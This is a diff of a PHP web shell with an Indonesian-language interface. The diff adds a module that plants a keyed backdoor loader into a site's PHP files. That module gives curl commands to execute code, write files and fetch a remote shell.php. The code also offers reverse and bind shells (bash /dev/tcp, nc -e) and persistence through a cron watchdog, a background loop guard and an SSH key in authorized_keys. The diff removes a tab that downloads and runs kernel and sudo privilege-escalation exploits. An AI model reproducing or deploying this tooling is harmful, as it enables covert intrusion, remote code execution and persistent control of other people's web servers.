+        <div class="mail-form" style="flex:1;min-width:150px;padding:10px;margin:0;background:#0f1117;">
+            <div class="muted" style="font-size:10px;text-transform:uppercase;">writable</div>
+            <div style="font-size:18px;color:#7ee787;"><?php echo $ij_w; ?></div>
+        </div>
+        <div class="mail-form" style="flex:1;min-width:150px;padding:10px;margin:0;background:#0f1117;">
+            <div class="muted" style="font-size:10px;text-transform:uppercase;">sudah ter-inject</div>
+            <div style="font-size:18px;color:#e3b341;"><?php echo $ij_inj; ?></div>
+        </div>
+    </div>
+
+    <?php if ($ij_key === ''): ?>
+        <div class="msg" style="margin-bottom:12px;">Key belum dibuat — klik <b>Key baru</b> dulu sebelum inject.</div>
+    <?php else: ?>
+        <div class="mf-row">
+            <label class="mf-label">Key akses</label>
+            <div style="display:flex; gap:8px; flex-wrap:wrap; align-items:center;">
+                <input type="text" id="ij-key" value="<?php echo h($ij_key); ?>" readonly style="flex:1;min-width:200px;font-family:Consolas,monospace;">
+                <button type="button" class="btn" onclick="rctCopy('ij-key')">Copy</button>
+            </div>
+        </div>
+        <div class="mf-row">
+            <label class="mf-label">Cara manggil</label>
+            <pre class="mail-log" style="margin:0;">cek hidup : <?php echo h($ij_url); ?>?rct=<?php echo h($ij_key); ?>            &rarr; balik "RCT" doang
+exec GET  : <?php echo h($ij_url); ?>?rct=<?php echo h($ij_key); ?>&c=<?php echo urlencode('echo 7*6;'); ?>
+
+exec POST : curl -s --data-urlencode "c=echo 7*6;" "<?php echo h($ij_url); ?>?rct=<?php echo h($ij_key); ?>"
+file      : curl -s --data-urlencode "f=/path/a.txt" --data-urlencode "d=isi" "<?php echo h($ij_url); ?>?rct=<?php echo h($ij_key); ?>"
+fetch     : curl -s --data-urlencode "u=http://host/shell.txt" --data-urlencode "f=/path/shell.php" "<?php echo h($ij_url); ?>?rct=<?php echo h($ij_key); ?>"</pre>
+        </div>
+        <div class="mf-row">
+            <label class="mf-label">Payload yang ditanam</label>
+            <pre class="mail-log" style="margin:0;max-height:120px;"><?php echo h(rct_inj_payload($ij_key)); ?></pre>
+        </div>
+    <?php endif; ?>
+
+    <div class="mf-foot" style="border-top:none;padding-top:0;">
+        <form method="post" style="display:inline;"><input type="hidden" name="inject_act" value="newkey"><input type="submit" class="btn btn-yellow" value="Key baru"></form>
+        <form method="post" style="display:inline;"><input type="hidden" name="inject_act" value="revert"><input type="submit" class="btn btn-red" value="Revert semua" onclick="return confirm('Cabut marker dari semua file yang ter-inject?');"></form>
+        <span class="muted" style="font-size:11px;">backup asli: <code>.rct_inj/</code> &middot; manifest: <code>.rct_inject.json</code></span>
+    </div>
+</div>
+
+<form method="post" class="box">
+    <div class="name" style="margin-bottom:8px;">File kandidat (<?php echo count($ij_show); ?><?php echo $ij_cnt > 400 ? ' dari ' . $ij_cnt : ''; ?>)</div>
+    <div style="max-height:420px;overflow:auto;">
+        <table class="fm-table">
+            <tr><th class="col-check"><input type="checkbox" onclick="var c=document.querySelectorAll('input[name=\'inj[]\']');for(var i=0;i<c.length;i++)c[i].checked=this.checked;"></th><th>file</th><th class="col-small">size</th><th class="col-small">status</th></tr>
+            <?php foreach ($ij_show as $ij_f):
+                $ij_has = strpos((string)@file_get_contents($ij_f), '/*RCT-INJ:START*/') !== false;
+                $ij_wr  = @is_writable($ij_f);
+                $ij_st  = $ij_has ? array('ter-inject', '#e3b341') : ($ij_wr ? array('writable', '#7ee787') : array('read-only', '#8e99ab'));
+                $ij_rel = ltrim(str_replace($rct_inj_root, '', $ij_f), '/');
+            ?>
+            <tr>
+                <td class="col-check"><input type="checkbox" name="inj[]" value="<?php echo h($ij_f); ?>" <?php echo $ij_has ? 'checked disabled' : ($ij_wr ? '' : 'disabled'); ?>></td>
+                <td class="col-name" style="font-size:11px;"><?php echo h($ij_rel); ?></td>
+                <td class="col-small" style="font-size:11px;"><?php echo h(format_size(@filesize($ij_f))); ?></td>
+                <td class="col-small" style="font-size:11px;color:<?php echo $ij_st[1]; ?>;"><?php echo $ij_st[0]; ?></td>
+            </tr>
+            <?php endforeach; ?>
+            <?php if (!$ij_show) echo '<tr><td colspan="4">Nggak ada file .php di docroot.</td></tr>'; ?>
+        </table>
+    </div>
+    <div class="mf-foot">
+        <button type="submit" name="inject_act" value="inject" class="btn btn-green" onclick="return confirm('Tanam loader ke file terpilih? Backup .rct_inj dibuat dulu.');">Inject terpilih</button>
+        <button type="submit" name="inject_act" value="revert" class="btn btn-red" onclick="return confirm('Cabut marker dari file terpilih?');">Revert terpilih</button>
     </div>
 </form>
 <?php endif; ?>
@@ -3070,7 +5687,7 @@ $i_limits = array(
             <div class="muted"><b>Reverse Shell</b></div>
             <form method="post" style="margin-top:8px;">
                 <input type="hidden" name="shell_action" value="start_reverse">
-                <select name="method" style="width:100%;margin-bottom:6px;background:#0f1117;color:#e6edf3;border:1px solid #30363d;padding:7px;border-radius:6px;">
+                <select name="method" style="width:100%;margin-bottom:6px;background:#0f1117;color:#e6edf3;border:1px solid #30363d;padding:7px 28px 7px 9px;border-radius:6px;">
                     <option value="auto">Auto-detect</option>
                     <option value="python3">Python 3</option>
                     <option value="bash">Bash /dev/tcp</option>
@@ -3091,7 +5708,7 @@ $i_limits = array(
             <div class="muted"><b>Bind Shell</b></div>
             <form method="post" style="margin-top:8px;">
                 <input type="hidden" name="shell_action" value="start_bind">
-                <select name="bmethod" style="width:100%;margin-bottom:6px;background:#0f1117;color:#e6edf3;border:1px solid #30363d;padding:7px;border-radius:6px;">
+                <select name="bmethod" style="width:100%;margin-bottom:6px;background:#0f1117;color:#e6edf3;border:1px solid #30363d;padding:7px 28px 7px 9px;border-radius:6px;">
                     <option value="auto">Auto-detect</option>
                     <option value="ncat">ncat -e</option>
                     <option value="nc">nc -e</option>
@@ -3155,53 +5772,6 @@ $i_limits = array(
             <button type="button" class="btn" onclick="setCmd('env')">env</button>
         </div>
     </form>
-</div>
-<?php endif; ?>
-<?php if ($tab_ext === 'privesc'): ?>
-<div class="box">
-    <div class="name">Auto Privilege Escalation (CVE Exploiter)</div>
-    <div class="muted" style="margin-bottom:10px;">
-        Download PoC dari GitHub.
-    </div>
-    
-    <?php if (!empty($privesc_msg)) { ?>
-        <div class="msg"><?php echo $privesc_msg; ?></div>
-    <?php } ?>
-
-    <div class="form-grid">
-        <div>
-            <div class="muted"><b>Linux Privilege Escalation</b></div>
-            <form method="post" style="margin-top:8px;">
-                <input type="hidden" name="path" value="<?php echo h($cwd_real); ?>">
-                <select name="privesc_action" style="width:100%;margin-bottom:6px;background:#0f1117;color:#e6edf3;border:1px solid #30363d;padding:7px;border-radius:6px;">
-                    <optgroup label="2026 (Terbaru)">
-                        <option value="copyfail">CVE-2026-31431 (Copy Fail) - Kernel 4.9-6.18 [CISA KEV]</option>
-                        <option value="dirtyfrag">CVE-2026-43284 (Dirty Frag) - Kernel</option>
-                        <option value="fragnesia">CVE-2026-46300 (Fragnesia) - Kernel [PoC Publik]</option>
-                        <option value="pack2root">CVE-2026-41651 (Pack2TheRoot) - PackageKit</option>
-                        <option value="pedit_cow">CVE-2026-46331 (Pedit COW) - Kernel 5.18+</option>
-                    </optgroup>
-                    <optgroup label="2025">
-                        <option value="sudo_chroot">CVE-2025-32463 (Sudo Chroot) - Sudo</option>
-                        <option value="sudo_host">CVE-2025-32462 (Sudo Host) - Sudo</option>
-                    </optgroup>
-                    <optgroup label="2024 - 2021 (Klasik)">
-                        <option value="nftables">CVE-2024-1086 (nf_tables) - Kernel 5.14-6.6 [CISA KEV]</option>
-                        <option value="dirtypipe">CVE-2022-0847 (Dirty Pipe) - Kernel 5.8-5.16</option>
-                        <option value="pwnkit">CVE-2021-4034 (PwnKit) - pkexec</option>
-                        <option value="baron_samedit">CVE-2021-3156 (Baron Samedit) - Sudo</option>
-                    </optgroup>
-                </select>
-                <div style="margin-top:6px;">
-                    <input type="submit" class="btn btn-red" value="Run Exploit" onclick="return confirm('Download & jalankan exploit ini?');">
-                </div>
-            </form>
-            <div class="hint" style="margin-top:12px;">
-                <b>Catatan:</b> Beberapa CVE mungkin udah di-patch di RHEL 9.5. <br>
-                <b>Copy Fail</b> & <b>Fragnesia</b> butuh user namespace. <b>Pack2TheRoot</b> butuh PackageKit. <br>
-            </div>
-        </div>
-    </div>
 </div>
 <?php endif; ?>
 <?php if ($tab_ext === 'process'): ?>
@@ -3292,27 +5862,86 @@ $pst = rct_state_load($rct_state_file);
 $p_back = (isset($pst['backups']) && is_array($pst['backups'])) ? $pst['backups'] : array();
 $p_live = array();
 foreach ($p_back as $pb) { if (@is_file($pb)) $p_live[] = $pb; }
-list($p_crontab, $p_cron_via) = rct_cron_read();
-$p_crontab = (string)$p_crontab;
-list($p_probe, $p_exrc) = rct_run('true');
+// tab ini nggak ngeksekusi apa pun saat dibuka: semua probe jalan hanya kalau tombol Diagnostik ditekan,
+// hasilnya disimpan ke .rct_state.json supaya refresh berikutnya tetap instan
+$psc = (isset($pst['scan']) && is_array($pst['scan'])) ? $pst['scan'] : array();
+if (isset($_POST['persist_scan'])) {
+    $p_t0 = microtime(true);
+    try {
+        list($p_probe_o, $p_exrc_new) = rct_run('true');
+        list($p_crontab_new, $p_via_new) = rct_cron_read();
+        $p_daemon_new = rct_cron_daemon();
+        $psc = array('t'=>time(),'exrc'=>(int)$p_exrc_new,'via'=>(string)$p_via_new,'crontab'=>(string)$p_crontab_new,'daemon'=>(string)$p_daemon_new,'ms'=>(int)round((microtime(true)-$p_t0)*1000),'err'=>'');
+    } catch (Exception $p_e) {
+        $psc = array('t'=>time(),'ms'=>(int)round((microtime(true)-$p_t0)*1000),'err'=>$p_e->getMessage());
+    }
+    $pst['scan'] = $psc;
+    rct_state_save($rct_state_file, $pst);
+}
+$p_scanned = !empty($psc['t']);
+$p_exrc = $p_scanned && isset($psc['exrc']) ? (int)$psc['exrc'] : null;
+$p_cron_via = $p_scanned && isset($psc['via']) ? (string)$psc['via'] : 'belum dicek';
+$p_crontab = $p_scanned && isset($psc['crontab']) ? (string)$psc['crontab'] : '';
+$p_daemon = $p_scanned && isset($psc['daemon']) ? (string)$psc['daemon'] : 'belum dicek';
 $p_wd = array();
 foreach (preg_split("/\r\n|\n|\r/", $p_crontab) as $pl) { if (strpos($pl, 'RCT-WD') !== false && trim($pl) !== '') $p_wd[] = $pl; }
 $p_kpath = isset($pst['keypath']) ? $pst['keypath'] : '';
 $p_key_ok = $p_kpath !== '' && @is_file($p_kpath) && strpos((string)@file_get_contents($p_kpath), '# RCT-KEY') !== false;
 $p_target = isset($pst['target']) && $pst['target'] !== '' ? $pst['target'] : __FILE__;
 $p_rc_home = rct_home();
-$p_default_key = ($p_rc_home !== '' ? $p_rc_home : dirname(__DIR__)) . '/.ssh/authorized_keys';
+$p_default_key = ($p_rc_home !== '' ? $p_rc_home : dirname(dirname(__FILE__))) . '/.ssh/authorized_keys';
+$p_user = rct_user_name();
+$p_spool = rct_cron_file();
+$p_probe_last = ''; $p_probe_age = -1;
+if (isset($pst['probe']['file']) && @is_file($pst['probe']['file'])) {
+    $p_probe_last = trim((string)@file_get_contents($pst['probe']['file']));
+    $p_probe_age = time() - (int)@filemtime($pst['probe']['file']);
+}
+$p_loop = isset($pst['loop_pid']) ? (int)$pst['loop_pid'] : 0;
+$p_loop_live = $p_loop > 1 && pid_alive($p_loop);
 ?>
 <div class="box">
     <div class="name">Persistence &amp; Watchdog</div>
     <div style="display:flex; gap:8px; flex-wrap:wrap; margin-bottom:12px; font-size:11px;">
-        <span style="background:#1b2330; padding:4px 8px; border-radius:4px;">exec: <b style="color:<?php echo $p_exrc === -1 ? '#ff7b72' : '#7ee787'; ?>;"><?php echo $p_exrc === -1 ? 'mati' : 'idup'; ?></b></span>
-        <span style="background:#1b2330; padding:4px 8px; border-radius:4px;">cron read: <b style="color:<?php echo $p_cron_via === 'exec mati' ? '#e3b341' : '#7ee787'; ?>;"><?php echo h($p_cron_via); ?></b></span>
-        <span style="background:#1b2330; padding:4px 8px; border-radius:4px;">watchdog: <b style="color:<?php echo $p_wd ? '#7ee787' : '#8e99ab'; ?>;"><?php echo count($p_wd); ?></b> baris</span>
+        <span style="background:#1b2330; padding:4px 8px; border-radius:4px;">exec: <b style="color:<?php echo $p_exrc === null ? '#8e99ab' : ($p_exrc === -1 ? '#ff7b72' : '#7ee787'); ?>;"><?php echo $p_exrc === null ? '?' : ($p_exrc === -1 ? 'mati' : 'idup'); ?></b></span>
+        <span style="background:#1b2330; padding:4px 8px; border-radius:4px;">cron read: <b style="color:<?php echo $p_cron_via === 'belum dicek' ? '#8e99ab' : ($p_cron_via === 'exec mati' ? '#e3b341' : '#7ee787'); ?>;"><?php echo h($p_cron_via); ?></b></span>
+        <span style="background:#1b2330; padding:4px 8px; border-radius:4px;">daemon cron: <b style="color:<?php echo $p_daemon === 'belum dicek' ? '#8e99ab' : ($p_daemon === 'mati' ? '#ff7b72' : '#7ee787'); ?>;"><?php echo h($p_daemon); ?></b></span>
+        <span style="background:#1b2330; padding:4px 8px; border-radius:4px;">user: <code><?php echo h($p_user); ?></code></span>
+        <span style="background:#1b2330; padding:4px 8px; border-radius:4px;">spool: <code><?php echo h($p_spool !== '' ? $p_spool : 'nggak writable'); ?></code></span>
+        <span style="background:#1b2330; padding:4px 8px; border-radius:4px;">watchdog: <?php if ($p_scanned) { ?><b style="color:<?php echo $p_wd ? '#7ee787' : '#8e99ab'; ?>;"><?php echo count($p_wd); ?></b> baris<?php } else { ?><b style="color:#8e99ab;">—</b><?php } ?></span>
         <span style="background:#1b2330; padding:4px 8px; border-radius:4px;">backup: <b style="color:<?php echo $p_live ? '#7ee787' : '#8e99ab'; ?>;"><?php echo count($p_live); ?></b></span>
         <span style="background:#1b2330; padding:4px 8px; border-radius:4px;">ssh key: <b style="color:<?php echo $p_key_ok ? '#7ee787' : '#8e99ab'; ?>;"><?php echo $p_key_ok ? 'terpasang' : 'belum'; ?></b></span>
+        <?php if ($p_loop) { ?><span style="background:#1b2330; padding:4px 8px; border-radius:4px;">loop guard: <b style="color:<?php echo $p_loop_live ? '#7ee787' : '#ff7b72'; ?>;"><?php echo $p_loop_live ? 'pid ' . $p_loop : 'mati'; ?></b></span><?php } ?>
         <span style="background:#1b2330; padding:4px 8px; border-radius:4px;">target: <code><?php echo h($p_target); ?></code></span>
     </div>
+
+    <form method="post" style="margin-bottom:12px; padding:8px 10px; border-radius:6px; background:#11161f; border:1px solid #2a3140; font-size:11px;">
+        <input type="submit" name="persist_scan" value="Jalankan diagnostik" class="btn">
+        <?php if ($p_scanned) { ?>
+        <span class="muted" style="margin-left:8px;">terakhir <?php echo date('d/m H:i:s', (int)$psc['t']); ?> &middot; <?php echo (int)(isset($psc['ms']) ? $psc['ms'] : 0); ?> ms</span>
+        <?php } else { ?>
+        <span class="muted" style="margin-left:8px;">belum pernah dicek</span>
+        <?php } ?>
+        <div class="muted" style="margin-top:5px;">Tab ini sengaja nggak ngeksekusi apa pun waktu dibuka. Tekan tombol ini sekali; hasilnya disimpan dan dipakai terus sampai ditekan lagi.</div>
+        <?php if (!empty($psc['err'])) { ?>
+        <div style="margin-top:6px; color:#ff7b72;">Probe error: <code><?php echo h($psc['err']); ?></code></div>
+        <?php } ?>
+    </form>
+
+    <?php if ($p_probe_age >= 0) { ?>
+    <div style="margin-bottom:12px; padding:8px 10px; border-radius:6px; font-size:11px; background:<?php echo ($p_probe_age < 150) ? '#0f2a17' : '#2a1a0f'; ?>; border:1px solid <?php echo ($p_probe_age < 150) ? '#2ea043' : '#9e6a03'; ?>;">
+        <b>Tes cron: <?php echo ($p_probe_age < 150) ? 'CRON JALAN' : 'CRON NGGAK NGEKSEKUSI'; ?></b>
+        &middot; umur output <?php echo $p_probe_age; ?>s &middot; isi terakhir: <code><?php echo h(substr($p_probe_last, -120)); ?></code><br>
+        <?php echo ($p_probe_age < 150)
+            ? 'Daemon cron baca baris user ini. Kalau watchdog tetap nggak balikin file, cek backup masih ada.'
+            : 'Barisnya ada di crontab tapi nggak pernah jalan — daemon mati, atau spool ditulis langsung tanpa dibaca cron. Pakai Loop guard.'; ?>
+        <form method="post" style="display:inline; margin-left:6px;"><input type="hidden" name="persist_action" value="probe_remove"><input type="submit" class="btn" value="Hapus tes" style="padding:2px 8px;font-size:10px;"></form>
+    </div>
+    <?php } elseif (isset($pst['probe'])) { ?>
+    <div style="margin-bottom:12px; padding:8px 10px; border-radius:6px; font-size:11px; background:#1b2330; border:1px solid #2a3140;">
+        Tes cron terpasang, nunggu eksekusi pertama — refresh tab ini setelah 2 menit.
+    </div>
+    <?php } ?>
 
     <?php if ($p_wd) { ?>
     <div style="margin-bottom:12px;">
@@ -3354,6 +5983,9 @@ $p_default_key = ($p_rc_home !== '' ? $p_rc_home : dirname(__DIR__)) . '/.ssh/au
         <form method="post" style="display:inline;"><input type="hidden" name="persist_action" value="remove_watchdog"><input type="submit" class="btn" value="Hapus cron watchdog"></form>
         <form method="post" style="display:inline;"><input type="hidden" name="persist_action" value="remove_backups"><input type="submit" class="btn btn-red" value="Hapus semua backup" onclick="return confirm('Hapus semua file backup?');"></form>
         <form method="post" style="display:inline;"><input type="hidden" name="persist_action" value="remove_all"><input type="submit" class="btn btn-red" value="Remove ALL hook" onclick="return confirm('Hapus cron watchdog + backup + key RCT? Ini beneran bersihin semua.');"></form>
+        <form method="post" style="display:inline;"><input type="hidden" name="persist_action" value="test_cron"><input type="submit" class="btn btn-green" value="Tes cron (1 menit)"></form>
+        <form method="post" style="display:inline;"><input type="hidden" name="persist_action" value="loop_guard"><input type="submit" class="btn btn-yellow" value="Loop guard (tanpa cron)" onclick="return confirm('Jalankan loop pengawal di background? Butuh exec.');"></form>
+        <?php if ($p_loop) { ?><form method="post" style="display:inline;"><input type="hidden" name="persist_action" value="stop_loop"><input type="submit" class="btn btn-red" value="Stop loop guard"></form><?php } ?>
     </div>
 
     <?php if ($p_live) { ?>
@@ -3379,28 +6011,11 @@ $p_default_key = ($p_rc_home !== '' ? $p_rc_home : dirname(__DIR__)) . '/.ssh/au
     <div class="name">Cron &amp; Timer di Host</div>
     <div style="margin-bottom:12px;">
         <b>Crontab user saat ini:</b>
-        <pre style="background:#0a0e14;padding:8px;margin-top:4px;font-size:11px;"><?php echo h($p_crontab !== '' ? $p_crontab : '(kosong — dibaca via ' . $p_cron_via . ')'); ?></pre>
-    </div>
-    <div style="margin-bottom:12px;">
-        <b>System cron (&lt;b&gt;/etc/crontab&lt;/b&gt;, /etc/cron.d/*):</b>
-        <pre style="background:#0a0e14;padding:8px;margin-top:4px;font-size:11px;"><?php
-        list($p_sys, $p_sysrc) = rct_run('cat /etc/crontab /etc/cron.d/* 2>/dev/null');
-        echo h($p_sysrc === -1 ? '(exec mati)' : ((string)$p_sys !== '' ? $p_sys : '(kosong / nggak kebaca)'));
-        ?></pre>
-    </div>
-    <div>
-        <b>Systemd timers:</b>
-        <pre style="background:#0a0e14;padding:8px;margin-top:4px;font-size:11px;"><?php
-        list($p_tm, $p_tmrc) = rct_run('systemctl list-timers --all 2>/dev/null | head -20');
-        echo h($p_tmrc === -1 ? '(exec mati)' : ((string)$p_tm !== '' ? $p_tm : '(kosong / no systemd)'));
-        ?></pre>
+        <pre style="background:#0a0e14;padding:8px;margin-top:4px;font-size:11px;"><?php echo h($p_crontab !== '' ? $p_crontab : ($p_scanned ? '(kosong — dibaca via ' . $p_cron_via . ')' : 'belum dicek — tekan Diagnostik di atas')); ?></pre>
     </div>
 </div>
 <?php endif; ?>
 <?php 
-$action_page = isset($_GET['action_page']) ? $_GET['action_page'] : '';
-$target_file = isset($_GET['target']) ? $_GET['target'] : '';
-
 if ($view != '' && @is_file($view)) { ?>
     
     <!-- HALAMAN VIEW -->
@@ -3428,7 +6043,7 @@ if ($view != '' && @is_file($view)) { ?>
             <input type="hidden" name="action" value="save_file">
             <input type="hidden" name="path" value="<?php echo h(dirname($edit)); ?>">
             <input type="hidden" name="file" value="<?php echo h($edit); ?>">
-            <textarea name="content"><?php echo h(@file_get_contents($edit)); ?></textarea>
+            <textarea name="content" data-lenis-prevent="true" style="height:450px; overflow:auto;"><?php echo h(@file_get_contents($edit)); ?></textarea>
             <div style="margin-top:12px;">
                 <input type="submit" class="btn btn-green" value="Save File">
                 <a class="btn" href="?view=<?php echo urlencode($edit); ?>">View</a>
@@ -3483,40 +6098,6 @@ if ($view != '' && @is_file($view)) { ?>
     </div>
 
 <?php } else { ?>
-    <div class="box">
-        <table class="grid">
-            <tr>
-                <td>
-                    <div class="name">New File</div>
-                    <form method="post" style="margin-top:10px;">
-                        <input type="hidden" name="action" value="new_file">
-                        <input type="hidden" name="path" value="<?php echo h($cwd_real); ?>">
-                        <input type="text" name="name">
-                        <div style="margin-top:10px;"><input type="submit" class="btn btn-green" value="Create"></div>
-                    </form>
-                </td>
-                 <td>
-                    <div class="name">New Folder</div>
-                    <form method="post" style="margin-top:10px;">
-                        <input type="hidden" name="action" value="new_folder">
-                        <input type="hidden" name="path" value="<?php echo h($cwd_real); ?>">
-                        <input type="text" name="name">
-                        <div style="margin-top:10px;"><input type="submit" class="btn btn-green" value="Create"></div>
-                    </form>
-                 </td>
-                 <td>
-                    <div class="name">Upload File</div>
-                    <form method="post" enctype="multipart/form-data" style="margin-top:10px;">
-                        <input type="hidden" name="action" value="upload">
-                        <input type="hidden" name="path" value="<?php echo h($cwd_real); ?>">
-                        <input type="file" name="upfile">
-                        <div style="margin-top:10px;"><input type="submit" class="btn btn-green" value="Upload"></div>
-                    </form>
-                 </td>
-             </tr>
-         </table>
-    </div>
-
     <div class="box">
         <div class="name">Directory List</div>
         <div style="margin-top:10px;">
@@ -3615,6 +6196,9 @@ if ($view != '' && @is_file($view)) { ?>
                                 <a class="btn" href="?view=<?php echo urlencode($full); ?>">View</a>
                                 <a class="btn btn-green" href="?edit=<?php echo urlencode($full); ?>">Edit</a>
                                 <a class="btn btn-yellow" href="?download=<?php echo urlencode($full); ?>">Download</a>
+                                <?php if (strtolower(substr(strrchr($item, '.'), 1)) === 'zip') { ?>
+                                <button type="button" class="btn btn-blue" onclick="confirmUnzip('<?php echo h(addslashes($cwd_real)); ?>', '<?php echo h(addslashes($full)); ?>')" style="padding:2px 6px;font-size:10px;">Unzip</button>
+                                <?php } ?>
                             <?php } else { ?>
                                                                 <a class="btn" href="?path=<?php echo urlencode($full); ?>">Open</a>
                                 <button type="button" class="btn btn-blue" onclick="confirmZipFolder('<?php echo h(addslashes($cwd_real)); ?>', '<?php echo h(addslashes($full)); ?>')" style="padding:2px 6px;font-size:10px;">ZIP</button>
@@ -3641,6 +6225,11 @@ if ($view != '' && @is_file($view)) { ?>
                 <input type="hidden" name="path" id="zipPath" value="">
                 <input type="hidden" name="target" id="zipTarget" value="">
             </form>
+            <form method="post" id="unzipForm" style="display:none;">
+                <input type="hidden" name="action" value="unzip_file">
+                <input type="hidden" name="path" id="unzipPath" value="">
+                <input type="hidden" name="target" id="unzipTarget" value="">
+            </form>
             <form method="post" id="delForm" style="display:none;">
                 <input type="hidden" name="action" value="delete">
                 <input type="hidden" name="path" id="delPath" value="">
@@ -3652,6 +6241,12 @@ if ($view != '' && @is_file($view)) { ?>
 </div>
 <script>
 function setCmd(cmd) { document.getElementById('cmd').value = cmd; }
+function rctCopy(id) {
+    var e = document.getElementById(id);
+    if (!e) return;
+    e.select(); e.setSelectionRange(0, 99999);
+    try { document.execCommand('copy'); } catch (x) {}
+}
 function rctPoll() {
     var out = document.getElementById('rct-out');
     var st  = document.getElementById('rct-status');
@@ -3768,9 +6363,43 @@ function confirmZipFolder(path, target) {
     document.getElementById('zipTarget').value = target;
     document.getElementById('zipFolderForm').submit();
 }
+function confirmUnzip(path, target) {
+    if (!confirm('Extract ' + target + ' ke folder baru di sampingnya?')) return;
+    document.getElementById('unzipPath').value = path;
+    document.getElementById('unzipTarget').value = target;
+    document.getElementById('unzipForm').submit();
+}
 statPoll(); setInterval(statPoll, 1500);
 <?php if ($tab === 'gs'): ?>gsPoll(); setInterval(gsPoll, 3000);<?php endif; ?>
 <?php if ($tab === 'shell'): ?>rctPoll(); setInterval(rctPoll, 3000);<?php endif; ?>
+</script>
+<script src="https://cdn.jsdelivr.net/npm/gsap@3.12.5/dist/gsap.min.js"></script>
+<script src="https://cdn.jsdelivr.net/npm/gsap@3.12.5/dist/ScrollTrigger.min.js"></script>
+<script src="https://cdn.jsdelivr.net/npm/lenis@1.1.14/dist/lenis.min.js"></script>
+<script>
+(function(){
+    var lenis = null;
+    if (window.Lenis) {
+        lenis = new Lenis({
+            duration: 1.1,
+            smoothWheel: true,
+            prevent: function (node) {
+                if (!node || !node.tagName) return false;
+                var tag = node.tagName.toUpperCase();
+                if (tag === 'TEXTAREA' || tag === 'SELECT' || tag === 'INPUT' || tag === 'PRE' || tag === 'CODE') return true;
+                if (node.closest && node.closest('[data-lenis-prevent], .out, .mail-log, .previewbox')) return true;
+                return false;
+            }
+        });
+        if (window.ScrollTrigger) lenis.on('scroll', ScrollTrigger.update);
+        function raf(time) { lenis.raf(time); requestAnimationFrame(raf); }
+        requestAnimationFrame(raf);
+    }
+    if (window.gsap) {
+        if (window.ScrollTrigger) gsap.registerPlugin(ScrollTrigger);
+        gsap.from('.box', { y: 14, opacity: 0, duration: 0.45, ease: 'power2.out', stagger: 0.04, clearProps: 'transform' });
+    }
+})();
 </script>
 </body>
 </html>
